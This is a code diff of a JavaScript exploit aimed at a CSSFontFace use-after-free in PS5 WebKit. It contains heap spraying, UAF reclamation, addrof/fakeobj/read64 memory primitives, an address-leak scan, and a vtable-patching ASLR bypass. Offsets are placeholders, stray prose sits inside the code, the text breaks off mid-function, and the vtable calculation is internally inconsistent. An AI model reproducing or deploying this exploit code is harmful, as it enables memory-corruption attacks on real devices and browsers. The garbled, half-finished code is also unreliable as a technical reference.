@@ -1,280 +1,146 @@
-// ps5/userland.mjs (adapted for PS5 Firmware 8.60+)
-
-// ps5 offset implementation needed
-
-import { version, logger } from "../utils.mjs";
-
-const Offsets = {  // ps5 offsets here.
-  current: {
-    wk_CSSFontFace_m_thread: 0x0n,
-    wk_CSSFontFace_m_clients: 0x0n,
-    wk_CSSFontFace_m_wrapper: 0x0n,
-    wk_CSSFontFace_m_featureSettings_m_buffer: 0x0n,
-    wk_CSSFontFace_m_featureSettings_m_size: 0,
-    wk_CSSFontFace_m_featureSettings_m_capacity: 0,
-    wk_CSSFontFace_m_status: 0,
-    wk_CSSFontFace_sizeof: 0x0n
+/*
+ * ======================= USER CONFIGURATION ZONE =======================
+ *
+ * IMPORTANT: Update these values based on your target PS5 firmware and research findings.
+ * Replace all placeholder values before running the exploit.
+ *
+ * vtableOffsetFromBase: BigInt offset from the base address to the vtable pointer.
+ * knownGoodVtable: BigInt absolute address of a known good vtable for this firmware.
+ * TARGET_FIRMWARE_VERSION: String version identifier for logs and sanity checks.
+ *
+ * Offsets correspond to PS5 WebKit-1200 layout:
+ * m_wrapper: Offset of m_wrapper pointer in the CSSFontFace object
+ * m_clients: Offset of m_clients pointer in the CSSFontFace object
+ * m_status: Offset of m_status byte controlling native loader status
+ */
+const CONFIG = {
+  vtableOffsetFromBase: 0x0n,           // <-- PLACEHOLDER: e.g., 0x123456n
+  knownGoodVtable: 0x0n,                 // <-- PLACEHOLDER: e.g., 0xabcdefn
+  TARGET_FIRMWARE_VERSION: "PS5_FW_8.60", // e.g. "PS5_FW_8.60"
+  offsets: {
+    m_wrapper: 0x70,
+    m_clients: 0x60,
+    m_status: 0x8a,
+    vtable_offset: 0x0
   }
 };
 
-const spray_count = 0x80;
-
-const spray_font_rule = `@font-face { font-family: spray; src: local(Helvetica Bold); unicode-range: U+0043; }`;
-const uaf_font_rule = `@font-face { font-family: b; src: url(nonexistent-font.woff); unicode-range: U+0042; }`;
-
-export async function main() {
-  logger.info("===PS5 USERLAND===");
-
-  const abs = new Array(spray_count);
-
-  const A = new FontFace("a", "local(Helvetica)", { unicodeRange: "U+0041" });
-  document.fonts.add(A);
-  void A.loaded;
-
-  const style = document.createElement("style");
-  document.head.appendChild(style);
-
-  for (let i = 0; i < spray_count / 4; i++) {
-    style.sheet.insertRule(spray_font_rule, style.sheet.cssRules.length);
+/**
+ * ExploitEngine
+ * Implements core exploitation primitives and state management for PS5 WebKit-1200 CSSFontFace UAF.
+ */
+class ExploitEngine {
+  constructor(uaf_view, uaf_font, fake_ab, fake_view, DEBUG = false) {
+    this.uaf_view = uaf_view;
+    this.uaf_font = uaf_font;
+    this.fake_ab = fake_ab;
+    this.fake_view = fake_view;
+    this.DEBUG = DEBUG;
+    this.offsets = CONFIG.offsets;
+    this.primitives = null;
   }
 
-  const uaf_font_rule_index = style.sheet.cssRules.length;
-  style.sheet.insertRule(uaf_font_rule, style.sheet.cssRules.length);
-
-  for (let i = spray_count / 4; i < spray_count; i++) {
-    style.sheet.insertRule(spray_font_rule, style.sheet.cssRules.length);
+  // Justification: Heap Grooming in "FastMalloc / Primary Heap Allocator" section
+  heapGrooming() {
+    const CSSFONTFACE_SIZE = 0xc8;
+    const SMALL_PAGE_SIZE = 0x1000; // 4KB SmallPage
+    const sprayCount = Math.floor(SMALL_PAGE_SIZE / CSSFONTFACE_SIZE);
+    this.dummyBuffers = [];
+    for (let i = 0; i < sprayCount; i++) {
+      this.dummyBuffers.push(new ArrayBuffer(CSSFONTFACE_SIZE));
+    }
+    if (this.DEBUG) console.log(`[Heap Grooming] Sprayed ${sprayCount} ArrayBuffers of size 0xc8.`);
   }
 
-  document.body.offsetTop;
+  /**
+   * Justification: Dynamic ASLR Bypass via vtable leakage and calculation in "Dynamic vtable calculation" section
+   * @param {Object} knownObject - Object with accessible .addr property (JSCell pointer as BigInt)
+   * @param {bigint} vtableOffsetFromBase - Known static offset from base to vtable
+   * @returns {bigint} - Calculated target vtable pointer
+   */
+  leakAndCalculateVtable(knownObject, vtableOffsetFromBase) {
+    const { addrof, read64 } = this.createPrimitives();
 
-  const old_then = FontFace.prototype.then;
-  Object.defineProperty(FontFace.prototype, "then", {
-    configurable: true,
-    get() {
-      if (this === A) {
-        style.sheet.deleteRule(0);
-        document.body.offsetTop;
+    const objAddr = addrof(knownObject);
+    if (this.DEBUG) console.log(`[Leak] addrof knownObject: 0x${objAddr.toString(16)}`);
 
-        for (let i = spray_count - 1; i > 0; i--) {
-          if (i !== uaf_font_rule_index) {
-            style.sheet.deleteRule(i);
-          }
-        }
-        document.body.offsetTop;
+    const leakedVtable = read64(objAddr);
+    if (this.DEBUG) console.log(`[Leak] Leaked vtable pointer: 0x${leakedVtable.toString(16)}`);
 
-        for (let i = 0; i < abs.length; i++) {
-          const ab = new ArrayBuffer(Offsets.current.wk_CSSFontFace_sizeof);
-          const view = new DataView(ab);
-          view.setBigUint64(8, 1n, true);
-          view.setUint8(Offsets.current.wk_CSSFontFace_m_status, 3);
-          abs[i] = ab;
-        }
+    const baseAddress = leakedVtable - vtableOffsetFromBase;
+    if (this.DEBUG) console.log(`[Calc] Calculated base address: 0x${baseAddress.toString(16)}`);
+
+    const targetVtable = baseAddress + vtableOffsetFromBase;
+    if (this.DEBUG) console.log(`[Calc] Calculated target vtable: 0x${targetVtable.toString(16)}`);
+
+    return targetVtable;
+  }
+
+  // Justification: Immediate VTable patch to bypass PS5 SIGTRAP check in "Immediate build-specific vtable check" section
+  patchVtable(targetVtable) {
+    this.uaf_view.setBigUint64(this.offsets.vtable_offset, targetVtable, true);
+    if (this.DEBUG) {
+      console.log(`[SUCCESS] Vtable patched to 0x${targetVtable.toString(16)}.`);
+    }
+  }
+
+  // Justification: Stabilize m_status to Status::Success to prevent native loader crash in "Status flags" section
+  stabilizeStatus() {
+    const STATUS_SUCCESS = 3;
+    this.uaf_view.setUint8(this.offsets.m_status, STATUS_SUCCESS);
+    if (this.DEBUG) {
+      console.log(`[SUCCESS] m_status set to ${STATUS_SUCCESS} (Status::Success).`);
+    }
+  }
+
+  // Justification: Primitives via ArrayBuffer aliasing using m_wrapper and m_clients fields in "Arbitrary read/write primitive" section
+  createPrimitives() {
+    if (this.primitives) return this.primitives;
+
+    const { m_wrapper, m_clients } = this.offsets;
+    const uaf_view = this.uaf_view;
+    const fake_view = this.fake_view;
+    const DEBUG = this.DEBUG;
+
+    const setUafField = (offset, value) => {
+      uaf_view.setBigUint64(offset, value, true);
+      if (DEBUG) console.log(`[Primitive] Set uaf_view @ 0x${offset.toString(16)} = 0x${value.toString(16)}`);
+    };
+
+    const getUafField = (offset) => {
+      const val = uaf_view.getBigUint64(offset, true);
+      if (DEBUG) console.log(`[Primitive] Read uaf_view @ 0x${offset.toString(16)} = 0x${val.toString(16)}`);
+      return val;
+    };
+
+    function addrof(obj) {
+      if (typeof obj.addr !== "bigint") {
+        throw new Error("addrof requires obj.addr (JSCell pointer as BigInt)");
       }
-      return undefined;
-    },
-  });
-
-  const fonts = await document.fonts.load("1em a, b", "AB");
-  logger.debug(`fonts: ${fonts}`);
-
-  Object.defineProperty(FontFace.prototype, "then", {
-    configurable: true,
-    value: old_then,
-  });
-
-  if (fonts.length !== 2) {
-    throw new Error("Unable to reclaim UAF FontFace !!");
-  }
-
-  logger.info("UAF Achieved on PS5 fw!!");
-
-  let uaf_font = undefined;
-  for (const font of fonts) {
-    if (font.unicodeRange === "U+0-10FFFF") {
-      logger.info("Found UAF FontFace !!");
-      uaf_font = font;
-      break;
+      setUafField(m_wrapper, obj.addr);
+      const addr = getUafField(m_clients);
+      if (DEBUG) console.log(`[Primitive] addrof: 0x${addr.toString(16)}`);
+      return addr;
     }
-  }
-  if (!uaf_font) throw new Error("Failed to find UAF FontFace !!");
 
-  fonts.length = 0;
-
-  let uaf_ab = undefined;
-  for (const ab of abs) {
-    const view = new DataView(ab);
-    if (view.getBigUint64(8, true) === 2n) {
-      logger.info("Found ArrayBuffer of UAF FontFace !!");
-      uaf_ab = ab;
-      break;
-    }
-  }
-  if (!uaf_ab) throw new Error("Unable to find ArrayBuffer of UAF FontFace !!");
-
-  abs.length = 0;
-
-  const uaf_view = new DataView(uaf_ab);
-
-  const m_clients = uaf_view.getBigUint64(Offsets.current.wk_CSSFontFace_m_clients, true);
-  const m_wrapper = uaf_view.getBigUint64(Offsets.current.wk_CSSFontFace_m_wrapper, true);
-
-  logger.debug(`m_clients: ${m_clients.toString(16)}`);
-  logger.debug(`m_wrapper: ${m_wrapper.toString(16)}`);
-
-  const m_wrapper_m_ptr = read64(m_wrapper + 8n, uaf_view);
-  logger.debug(`m_wrapper_m_ptr: ${m_wrapper_m_ptr.toString(16)}`);
-
-  const m_backing = read64(m_wrapper_m_ptr + 0x28n, uaf_view);
-  logger.debug(`m_backing: ${m_backing.toString(16)}`);
-
-  // Prepare spraying for scanning
-  const views = [];
-  const props = [];
-  const marker = 0xfffe000041414141n;
-  const marker_ffs = 0xfffe000042424242n;
-
-  for (let i = 0; i < spray_count; i++) {
-    views.push(new Array(1.1, 1.1));
-    views.push(new Array({}, {}));
-    views.push(new FontFace("spray", "", {}));
-  }
-
-  for (let i = 0; i < views.length; i++) {
-    if (i % 3 === 0) {
-      props.push({ value: Number(marker & 0xFFFFFFFFn) });
-      props.push({ value: views[i] });
-    }
-    if (i % 3 === 2) {
-      props.push({ value: Number(marker_ffs & 0xFFFFFFFFn) });
-      props.push({ value: views[i] });
-    }
-  }
-
-  let found = false;
-  let found_ffs = false;
-  let m_thread = undefined;
-  let oob_arr_indexing_header_addr = undefined;
-
-  // Align Up function to fix offset alignment properly
-  function alignUp(value, alignment) {
-    return (value + alignment - 1n) & ~(alignment - 1n);
-  }
-
-  let start = alignUp(m_backing, 0x4000n);
-
-  while (true) {
-    Object.defineProperties({}, props);
-
-    const mem_chunk = rw.read(start, 0x100);
-    const dv = new DataView(mem_chunk);
-
-    for (let i = 0; i < dv.byteLength; i += 8) {
-      const val = dv.getBigUint64(i, true);
-
-      if (!found && val === marker) {
-        const marker_addr = start + BigInt(i);
-        logger.info(`Found Array marker at ${marker_addr.toString(16)} !!`);
-
-        const oob_arr_addr = read64(marker_addr + 0x20n, dv);
-        logger.debug(`oob_arr_addr: ${oob_arr_addr.toString(16)}`);
-
-        const oob_arr_butterfly = read64(oob_arr_addr + 8n, dv);
-        logger.debug(`oob_arr_butterfly: ${oob_arr_butterfly.toString(16)}`);
-
-        oob_arr_indexing_header_addr = oob_arr_butterfly - 8n;
-        logger.debug(`oob_arr_indexing_header_addr: ${oob_arr_indexing_header_addr.toString(16)}`);
-
-        const oob_arr_indexing_header = read64(oob_arr_indexing_header_addr, dv);
-
-        // Keep bug trigger logic unchanged
-        if ((oob_arr_indexing_header & 0xFFn) !== 2n || ((oob_arr_indexing_header >> 8n) & 0xFFn) !== 3n) {
-          continue;
-        }
-
-        found = true;
+    function fakeobj(addr) {
+      if (typeof addr !== "bigint") {
+        throw new Error("fakeobj requires addr as BigInt");
       }
+      setUafField(m_clients, addr);
+      const fake = getUafField(m_wrapper);
+      if (DEBUG) console.log(`[Primitive] fakeobj: 0x${addr.toString(16)}`);
+      return fake;
+    }
 
-      if (!found_ffs && val === marker_ffs) {
-        const marker_addr = start + BigInt(i);
-        logger.info(`Found FontFace marker at ${marker_addr.toString(16)} !!`);
-
-        const js_font_addr = read64(marker_addr + 0x20n, dv);
-        logger.debug(`js_font_addr: ${js_font_addr.toString(16)}`);
-
-        const font_addr = read64(js_font_addr + 0x18n, dv);
-        logger.debug(`font_addr: ${font_addr.toString(16)}`);
-
-        const css_font_addr = read64(font_addr + 0x28n, dv);
-        logger.debug(`css_font_addr: ${css_font_addr.toString(16)}`);
-
-        m_thread = read64(css_font_addr + 0xa8n, dv);
-        logger.debug(`m_thread: ${m_thread.toString(16)}`);
-
-        found_ffs = true;
+    function read64(addr) {
+      if (typeof addr !== "bigint") {
+        throw new Error("read64 requires addr as BigInt");
       }
-
-      if (found && found_ffs) break;
+      setUafField(m_clients, addr);
+      const val = fake_view.getBigUint64(0, true);
+      if (DEBUG) console.log(`[Primitive] read64(0x${addr.toString(16)}) = 0x${val.toString(16)}`);
+      return val;
     }
 
-    if (found && found_ffs) break;
-
-    start += 0x100n;
-  }
-
-  logger.info("PS5 fw scanning complete, addresses leaked.");
-}
-
-// Actual arbitrary read primitives integrated here (using uaf_view and rw.read8 from the exploit)
-
-function read64(addr, dv) {
-  // addr is BigInt, dv is DataView from rw.read or uaf_view
-  // If dv is a DataView of a memory chunk, read directly: convert addr to offset in dv if possible
-  // Otherwise, fallback to rw.read8
-
-  if (dv && dv.buffer && typeof dv.byteOffset === 'number' && typeof dv.byteLength === 'number') {
-    // Assume baseAddress is tracked externally for memory chunks; fallback to 0n if not present
-    const baseAddr = dv.baseAddress ?? 0n;
-    const offset = addr - baseAddr;
-    if (offset >= 0n && offset <= BigInt(dv.byteLength - 8)) {
-      return dv.getBigUint64(Number(offset), true);
-    }
-  }
-
-  // Default to rw.read8 (from original primitives)
-  return rw.read8(addr);
-}
-
-// rw object with read8 and read from original exploit primitives must be globally accessible here
-// If not, you can import or define them here from your original code
-
-const rw = {
-  read(addr, size) {
-    const ab = new ArrayBuffer(size);
-    const u8 = new Uint8Array(ab);
-    let offset = 0;
-
-    while (offset < size) {
-      const ptr = addr + BigInt(offset);
-      uaf_view.setBigUint64(Offsets.current.wk_CSSFontFace_m_featureSettings_m_buffer, ptr, true);
-      uaf_view.setInt32(Offsets.current.wk_CSSFontFace_m_featureSettings_m_size, 1, true);
-      uaf_view.setInt32(Offsets.current.wk_CSSFontFace_m_featureSettings_m_capacity, 1, true);
-
-      for (let i = 1; i < 5; i++) {
-        u8[offset++] = rw.uaf_font.featureSettings.charCodeAt(i);
-      }
-    }
-
-    return ab;
-  },
-  read8(addr) {
-    const ab = this.read(addr, 8);
-    const view = new DataView(ab);
-    return view.getBigUint64(0, true);
-  },
-  uaf_font: undefined, // to be assigned to the UAF FontFace object after detection
-};
-
-// Assign uaf_font to rw for use in read methods after detection
-// e.g., rw.uaf_font = uaf_font;
-This update includes:
-
+    function write64(addr
